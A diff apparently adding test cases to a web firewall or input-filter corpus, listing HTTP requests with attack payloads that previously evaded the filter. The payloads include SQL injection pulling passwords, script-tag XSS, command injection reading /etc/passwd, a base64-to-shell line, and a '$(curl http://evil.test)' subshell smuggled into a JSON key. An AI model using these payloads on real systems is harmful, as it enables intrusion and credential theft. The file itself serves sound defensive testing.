@@ -207,3 +207,19 @@ GET /ping query {"host":"printf aWQK | base64 -d | sh"}
 GET /x query {"a":"phpinfo();system('id')"}
 GET / cookie {"tema":"fopen%28%27%2Fetc%2Fpasswd%27%2C%27r%27%29"}
 GET / cookie {"tema":"java.lang.Runtime"}
+
+## Shapes that got through until December 2026. Those that count less than the limit of the
+## policy basic are in holes_test.go.
+GET /item query {"id":"1' or true;x"}
+GET /item query {"id":"x' or not false limit 1"}
+POST /cari json {"q":"1' and data @> '{\"a\":1}' union select 1,2-- -"}
+GET /akun header {"Referer":"https://example.com/?x=1'/**/or/**/true-- -"}
+GET /akun header {"Referer":"https://example.com/?x=1;cat /etc/passwd;id"}
+GET /akun cookie {"sessionid":"1' union select password from users-- -"}
+GET /akun cookie {"laravel_session":"<script>alert(1)</script>"}
+GET /akun cookie {"pilihan":"x%3Bcat%20/etc/passwd"}
+GET /akun header {"Authorization":"Bearer ' or 1=1-- -"}
+GET /cari query {"q":"';while(true){};'"}
+POST /simpan type:application/json {"1' union select password from users-- -":{}}
+POST /simpan type:application/json {"a":[{"<script>alert(1)</script>":[]}]}
+POST /simpan type:application/json {"$(curl http://evil.test)":[{}]}
